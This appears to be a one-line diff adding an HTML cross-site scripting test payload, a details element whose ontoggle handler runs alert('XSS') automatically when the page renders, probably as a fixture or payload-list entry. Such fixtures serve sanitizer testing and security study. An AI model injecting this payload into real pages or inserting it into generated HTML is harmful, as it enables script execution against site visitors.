@@ -1,0 +1,1 @@
+<details open ontoggle=alert("XSS")><summary>test</summary></details>
